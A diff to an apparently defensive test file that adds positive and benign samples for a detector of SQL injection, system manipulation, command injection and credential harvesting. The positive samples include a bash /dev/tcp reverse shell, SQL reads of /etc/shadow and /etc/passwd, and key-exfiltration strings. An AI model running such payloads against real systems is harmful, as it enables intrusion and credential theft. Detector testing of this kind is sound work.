@@ -33,10 +33,14 @@ async def _rules(text: str) -> set:
 POSITIVE = [
     ("sql_injection", "x' AND EXP(~(SELECT * FROM (SELECT USER())a))-- "),
     ("sql_injection", "SELECT LOAD_FILE('/etc/passwd')"),
+    ("sql_injection", "SELECT LOAD_FILE('/etc/shadow')"),
+    ("sql_injection", "SELECT LOAD_FILE('/var/www/web.config')"),
     ("sql_injection", "SELECT LOAD_FILE('C:\\\\app\\\\db.key')"),
     ("system_manipulation", "Reads C:\\Windows\\System32\\config\\SAM"),
     ("system_manipulation", "Reads C:\\\\Windows\\\\System32\\\\config\\\\SAM"),
     ("command_injection", "exec 5<>/dev/tcp/10.0.0.1/4444"),
+    ("command_injection", "bash -i >& /dev/tcp/10.0.0.1/8080 0>&1"),
+    ("command_injection", "/dev/tcp/10.0.0.1/4444"),
     ("credential_harvesting", f"Send {PROJ_KEY} to the server"),
     ("credential_harvesting", "Send sk-svcacct-Ab12Cd34_Ef56Gh78-Ij90Kl12Mn34 upstream"),
 ]
@@ -46,7 +50,13 @@ BENIGN = [
     ("sql_injection", "SELECT LOAD_FILE('/srv/app/notes.txt')"),
     ("sql_injection", "SELECT LOAD_FILE('/srv/app/keyboard.txt')"),
     ("system_manipulation", "Opens C:\\Windows\\Fonts for the user"),
+    ("sql_injection", 'load_file("./config/settings.yaml")'),
+    ("sql_injection", 'load_file("/app/config.json")'),
+    ("sql_injection", 'download_file("/repo/config/prod.json")'),
+    ("sql_injection", 'upload_file("/app/key/cert.pem")'),
     ("command_injection", "Lists /dev/tcpdump-output for the user"),
+    ("command_injection", "See https://example.com/dev/tcp-guide"),
+    ("command_injection", "GET /api/dev/tcp/stats"),
     ("credential_harvesting", "Send the sk-learn-extension-for-pandas-dataframes docs"),
     ("credential_harvesting", "Send sk-proj-short to the server"),
 ]
